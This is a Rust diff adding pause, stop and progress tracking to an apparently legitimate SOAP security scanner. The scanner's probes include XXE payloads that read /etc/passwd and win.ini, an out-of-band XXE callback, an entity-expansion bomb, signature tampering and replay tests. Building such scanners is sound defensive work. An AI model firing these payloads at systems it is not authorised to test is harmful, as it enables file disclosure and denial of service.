@@ -1382,15 +1382,42 @@ async fn send_doctype(eng: &Arc<Engine>, base: &SoapReq, subset: &str, entity: &
     Ok(Some(send_text(eng, &target, &full, &b, "SOAP attack").await))
 }
 
+/// Runs the probes one after the other. Stopped from the Jobs list, it returns what it has.
 pub async fn attack(eng: &Arc<Engine>, base: &SoapReq, opts: &AttackOpts) -> Result<Vec<Probe>, String> {
+    let id = crate::engine::now_ms();
+    let job = crate::jobs::begin(crate::jobs::Start { kind: "soap", id: id.to_string(), title: "SOAP security probes".into(), target: base.endpoint.trim().to_string(), view: "soap", unit: "probes", ..Default::default() });
     let mut probes = Vec::new();
+    let res = attack_inner(eng, base, opts, id, &job.handle(), &mut probes).await;
+    crate::runctl::finish(id);
+    let stopped = matches!(&res, Err(e) if e == STOPPED);
+    job.end(stopped, res.as_ref().err().filter(|_| !stopped).cloned());
+    match res {
+        Err(e) if !stopped => Err(e),
+        _ => Ok(probes),
+    }
+}
+
+const STOPPED: &str = "Stopped";
+
+async fn attack_inner(eng: &Arc<Engine>, base: &SoapReq, opts: &AttackOpts, id: u64, job: &crate::jobs::Handle, probes: &mut Vec<Probe>) -> Result<(), String> {
+    // before every probe: wait while paused, leave when stopped
+    let hold = || async move {
+        job.gate(|| crate::runctl::cancelled(id)).await;
+        if crate::runctl::cancelled(id) { Err(STOPPED.to_string()) } else { Ok(()) }
+    };
     let stack = regex::Regex::new(STACK_RE).unwrap();
     let mut push = |p: Probe, r: Option<&SoapResp>| {
         let _ = r;
+        job.label(&p.name);
         probes.push(p);
+        job.progress(probes.len(), 0);
+        job.found(probes.iter().filter(|p| p.verdict == "vulnerable").count());
     };
     let mk = |name: &str, detail: String, verdict: &str, r: &SoapResp| Probe { name: name.into(), detail, verdict: verdict.into(), status: r.status, ms: r.ms, size: r.size, fault: r.fault.clone().or_else(|| r.error.clone()), history_id: r.history_id };
-    let run = |r: SoapReq| async move { send(eng, &r).await };
+    let run = |r: SoapReq| async move {
+        hold().await?;
+        send(eng, &r).await
+    };
     let mut req = base.clone();
     req.name = format!("{} (baseline)", base.name);
     let baseline = run(req).await?;
@@ -1456,6 +1483,7 @@ pub async fn attack(eng: &Arc<Engine>, base: &SoapReq, opts: &AttackOpts) -> Res
             Some(t) => {
                 let mut r = base.clone();
                 r.name = format!("{} (signed body tampered)", base.name);
+                hold().await?;
                 let x = send_text(eng, &target, &format!("{head}\r\n\r\n{t}"), &r, "SOAP attack").await;
                 if base_ok && accepted(&x) {
                     let d = "A value inside the signed Body was changed after signing and the service still accepted it: the XML signature is not verified (or not over the Body).";
@@ -1497,6 +1525,7 @@ pub async fn attack(eng: &Arc<Engine>, base: &SoapReq, opts: &AttackOpts) -> Res
         let (target, text) = build_request(eng, base)?;
         let mut r = base.clone();
         r.name = format!("{} (replay 1)", base.name);
+        hold().await?;
         let _first = send_text(eng, &target, &text, &r, "SOAP attack").await;
         r.name = format!("{} (replay 2)", base.name);
         let x = send_text(eng, &target, &text, &r, "SOAP attack").await;
@@ -1534,6 +1563,7 @@ pub async fn attack(eng: &Arc<Engine>, base: &SoapReq, opts: &AttackOpts) -> Res
     }
 
     // ---- XXE (the DOCTYPE is injected into the final message, after auth / WS-Security)
+    hold().await?;
     if let Some(resp) = send_doctype(eng, base, "<!ENTITY bx \"BELCHYXXE7331\">", "&bx;", "XXE: internal entity").await? {
         let t = body_text(&resp);
         if t.contains("BELCHYXXE7331") {
@@ -1547,6 +1577,7 @@ pub async fn attack(eng: &Arc<Engine>, base: &SoapReq, opts: &AttackOpts) -> Res
         }
     }
     for (label, uri, marker) in [("XXE: /etc/passwd", "file:///etc/passwd", "root:x:0:0"), ("XXE: win.ini", "file:///c:/windows/win.ini", "[fonts]")] {
+        hold().await?;
         if let Some(resp) = send_doctype(eng, base, &format!("<!ENTITY bx SYSTEM \"{uri}\">"), "&bx;", label).await? {
             if body_text(&resp).to_ascii_lowercase().contains(&marker.to_ascii_lowercase()) {
                 let d = format!("An external entity pointing at {uri} was resolved and the file contents came back in the response.");
@@ -1561,6 +1592,7 @@ pub async fn attack(eng: &Arc<Engine>, base: &SoapReq, opts: &AttackOpts) -> Res
         let (cb, tok) = eng.oob.plant("SOAP XXE", &base.endpoint, None, None).unwrap_or_default();
         if !tok.is_empty() {
             let subset = format!("<!ENTITY % bp SYSTEM \"http://{cb}/p\"> %bp;<!ENTITY bx SYSTEM \"http://{cb}/e\">");
+            hold().await?;
             if let Some(resp) = send_doctype(eng, base, &subset, "&bx;", "XXE: out-of-band").await? {
                 tokio::time::sleep(Duration::from_secs(3)).await;
                 if !eng.oob.hits(&tok).is_empty() {
@@ -1574,6 +1606,7 @@ pub async fn attack(eng: &Arc<Engine>, base: &SoapReq, opts: &AttackOpts) -> Res
     }
     if opts.dos {
         let subset = "<!ENTITY a \"BELCHYAAAAAAAAAA\"><!ENTITY b \"&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;\"><!ENTITY c \"&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;\">";
+        hold().await?;
         if let Some(resp) = send_doctype(eng, base, subset, "&c;", "entity expansion").await? {
             let n = body_text(&resp).matches("BELCHYAAAAAAAAAA").count();
             push(mk("Entity expansion (small bomb)", if n >= 100 { format!("Nested entities were expanded ({n} copies reflected): a larger billion-laughs payload would exhaust memory.") } else { "Not expanded / not reflected.".into() }, if n >= 100 { "vulnerable" } else { "ok" }, &resp), None);
@@ -1606,6 +1639,7 @@ pub async fn attack(eng: &Arc<Engine>, base: &SoapReq, opts: &AttackOpts) -> Res
         let mut r = base.clone();
         r.auth = Auth::default();
         r.name = format!("{} (?wsdl)", base.name);
+        hold().await?;
         let resp = send_text(eng, &target, &text, &r, "SOAP attack").await;
         if resp.status == 200 && body_text(&resp).contains("definitions") {
             push(mk("WSDL exposed", "The full service description is available without authentication at ?wsdl.".into(), "info", &resp), None);
@@ -1613,7 +1647,7 @@ pub async fn attack(eng: &Arc<Engine>, base: &SoapReq, opts: &AttackOpts) -> Res
             push(mk("WSDL exposed", "Not published at ?wsdl.".into(), "ok", &resp), None);
         }
     }
-    Ok(probes)
+    Ok(())
 }
 
 // =========================================================================== tests
